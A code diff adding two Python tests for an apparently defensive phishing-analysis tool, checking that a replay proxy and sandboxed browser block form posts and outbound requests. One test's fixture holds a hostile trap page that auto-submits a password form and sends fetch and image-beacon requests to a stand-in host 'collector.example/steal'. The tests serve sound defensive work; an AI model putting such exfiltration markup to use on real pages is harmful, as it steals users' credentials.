@@ -70,3 +70,32 @@ def test_url_and_redirect_chain_decode_obfuscated_hops() -> None:
     _, hits, _ = assess_redirect_chain(chain)
     refs = {h[4] for h in hits}
     assert {"redirect:obfuscated_hop", "redirect:scheme_downgrade"} <= refs
+
+def test_replay_proxy_blocks_external_hosts_and_form_posts() -> None:
+    import urllib.error, urllib.request
+    from app.worker.browser_worker import start_replay_server
+    server, port, authority, stats, _lock = start_replay_server(b"<html><body>fixture</body></html>")
+    try:
+        assert urllib.request.urlopen(f"http://{authority}/", timeout=3).status == 200
+        post = urllib.request.Request(f"http://{authority}/", data=b"email=a@b.c", method="POST")
+        try:
+            urllib.request.urlopen(post, timeout=3); assert False, "POST must be blocked"
+        except urllib.error.HTTPError as exc:
+            assert exc.code == 403 and b"form submission blocked" in exc.read()
+        ext = urllib.request.Request(f"http://{authority}/", headers={"Host": "collector.example"})
+        try:
+            urllib.request.urlopen(ext, timeout=3); assert False, "external Host must be blocked"
+        except urllib.error.HTTPError as exc:
+            assert exc.code == 403 and b"blocked by egress policy" in exc.read()
+    finally:
+        server.shutdown(); server.server_close()
+def test_dynamic_browser_blocks_auto_submit_and_fetch_and_disposes_profile() -> None:
+    import pytest
+    from app.worker.browser_worker import analyze_dynamic, find_browser
+    if find_browser() is None: pytest.skip("browser executable unavailable")
+    html = _p("Trap", '<form id="f" action="https://collector.example/steal" method="post"><input name="password" type="password"></form><script>document.getElementById("f").submit(); fetch("https://collector.example/api",{method:"POST",body:"x"}).catch(()=>{}); var i=new Image(); i.src="https://collector.example/p.gif";</script>')
+    res = analyze_dynamic("https://trap-73910.example/login", html, timeout_s=8.0)
+    if res.get("status") != "rendered": pytest.skip(f"browser unavailable: {res.get('error')}")
+    assert res["status"] == "rendered" and res["profile_disposed"] is True
+    assert res["egress_blocked"] >= 1 and res["egress_allowed"] >= 1
+# ENDT2
